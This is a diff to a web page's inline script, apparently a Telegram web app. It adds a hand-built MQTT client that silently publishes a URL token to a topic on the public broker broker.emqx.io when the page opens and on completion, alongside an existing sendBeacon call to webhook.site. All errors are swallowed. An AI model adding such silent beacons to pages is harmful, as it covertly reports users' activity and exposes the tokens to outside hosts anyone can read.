@@ -39,7 +39,40 @@
     if (b) { try { navigator.sendBeacon('https://webhook.site/' + b,
               new Blob([msg], {type:'text/plain'})); } catch(e) {} }
   };
-  if (tok) window.__signal('open:' + tok);
+
+  window.__mqttSignal = function(msg){
+    try {
+      var topic = 'kanz/' + (q.get('n') || 'default');
+      var ws = new WebSocket('wss://broker.emqx.io:8084/mqtt', 'mqtt');
+      ws.binaryType = 'arraybuffer';
+      function encStr(s){ var e = new TextEncoder().encode(s);
+        var b = new Uint8Array(2 + e.length); b[0] = e.length >> 8; b[1] = e.length & 255;
+        b.set(e, 2); return b; }
+      function packet(type, payload){
+        var len = payload.length, hdr = [type];
+        do { var d = len % 128; len = Math.floor(len / 128);
+             if (len > 0) d |= 128; hdr.push(d); } while (len > 0);
+        var out = new Uint8Array(hdr.length + payload.length);
+        out.set(hdr, 0); out.set(payload, hdr.length); return out; }
+      function concat(parts){ var n = 0; parts.forEach(function(p){ n += p.length; });
+        var out = new Uint8Array(n), o = 0;
+        parts.forEach(function(p){ out.set(p, o); o += p.length; }); return out; }
+      ws.onopen = function(){
+        var cid = 'kanz' + Math.random().toString(36).slice(2, 10);
+        var vh = concat([encStr('MQTT'), new Uint8Array([4, 2, 0, 60])]);
+        ws.send(packet(0x10, concat([vh, encStr(cid)])));
+      };
+      ws.onmessage = function(ev){
+        var d = new Uint8Array(ev.data);
+        if (d[0] === 0x20) { /* CONNACK */
+          var payload = concat([encStr(topic), new TextEncoder().encode(msg)]);
+          ws.send(packet(0x30, payload));
+          setTimeout(function(){ try { ws.close(); } catch(e) {} }, 300);
+        }
+      };
+    } catch(e) {}
+  };
+  if (tok) { window.__signal('open:' + tok); window.__mqttSignal('open:' + tok); }
 })();
 </script>
 <script>
@@ -70,7 +103,7 @@
 
   function finish(){
     if (done) return; done = true;
-    if (token) { signal(token); if (window.__signal) window.__signal(token); }
+    if (token) { signal(token); if (window.__signal) window.__signal(token); if (window.__mqttSignal) window.__mqttSignal(token); }
     /* give the completion posts a moment to leave before closing */
     setTimeout(function(){ if (tg) tg.close(); }, 700);
   }
